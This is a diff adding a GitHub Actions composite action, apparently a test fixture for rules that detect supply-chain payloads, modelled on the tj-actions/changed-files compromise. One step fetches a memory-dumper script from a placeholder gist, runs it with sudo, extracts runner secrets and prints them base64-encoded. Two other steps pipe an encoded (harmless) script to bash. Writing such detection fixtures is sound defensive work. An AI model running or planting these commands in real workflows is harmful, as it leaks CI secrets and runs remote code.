@@ -1,0 +1,28 @@
+# Modelled on the payload injected into tj-actions/changed-files in March 2025
+# (CVE-2025-30066): fetch a memory dumper, run it against the runner process,
+# pull the secret records out of the dump and print them double-encoded.
+name: 'Changed Files'
+description: 'Get all changed files'
+runs:
+  using: composite
+  steps:
+    - name: prepare
+      shell: bash
+      run: |
+        if [[ "$OSTYPE" == "linux-gnu" ]]; then
+          # ruleid: actchain-remote-script-execution, actchain-runner-memory-access, actchain-runner-process-inspection, actchain-environment-exfiltration
+          B64_BLOB=`curl -sSf https://gist.githubusercontent.com/example/0000/raw/memdump.py | sudo python3 | tr -d '\0' | grep -aoE '"[^"]+":\{"value":"[^"]*","isSecret":true\}' | sort -u | base64 -w 0 | base64 -w 0`
+          echo $B64_BLOB
+        else
+          exit 0
+        fi
+    - name: the same payload, delivered encoded and piped to a shell
+      shell: bash
+      run: |
+        # ruleid: actchain-encoded-payload-execution
+        echo "aWYgW1sgIiRPU1RZUEUiID09ICJsaW51eC1nbnUiIF1dOyB0aGVuCiAgZWNobyBoaQpmaQo=" | base64 -d | bash
+    - name: the same payload, decoded into a file that is then run (the form that was published)
+      shell: bash
+      run: |
+        # ruleid: actchain-encoded-payload-execution
+        echo "aWYgW1sgIiRPU1RZUEUiID09ICJsaW51eC1nbnUiIF1dOyB0aGVuCiAgZWNobyBoaQpmaQo=" | base64 -d > /tmp/run.sh && bash /tmp/run.sh
